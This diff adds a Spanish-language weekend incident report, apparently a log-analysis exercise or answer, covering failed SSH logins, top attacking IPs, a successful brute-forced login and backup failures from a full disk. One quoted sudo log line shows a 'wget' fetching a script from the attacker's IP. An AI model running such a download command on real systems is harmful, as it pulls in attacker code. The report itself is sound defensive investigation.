@@ -1,0 +1,18 @@
+INFORME FIN DE SEMANA — Ticket #02
+P1: Intentos fallidos
+120
+P2: Top de IPs atacantes
+     80 203.0.113.42
+     20 198.51.100.7
+     20 192.0.2.15
+P3: Acceso exitoso
+Aug 29 02:50:23 srv1 sshd[1319]: Failed password for sysadmin from 203.0.113.42 port 40097 ssh2
+Aug 29 02:51:34 srv1 sshd[1320]: Failed password for sysadmin from 203.0.113.42 port 44929 ssh2
+Aug 29 03:07:44 srv1 sshd[1399]: Accepted password for sysadmin from 203.0.113.42 port 44123 ssh2
+Aug 29 03:07:44 srv1 sshd[1399]: pam_unix(sshd:session): session opened for user sysadmin
+Aug 29 03:12:19 srv1 sudo[1402]:    sysadmin : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.42/x.sh
+Aug 29 03:29:02 srv1 sshd[1399]: pam_unix(sshd:session): session closed for user sysadmin
+-rw-r--r-- 1 root root 16 2026-08-29 03:12:30.000000000 -0300 /tmp/x.sh
+P4: Falla de respaldo
+[2026-08-29 01:31:03] tar: /backup/diario.tar.gz: No space left on device
+[2026-08-30 01:31:07] tar: /backup/diario.tar.gz: No space left on device
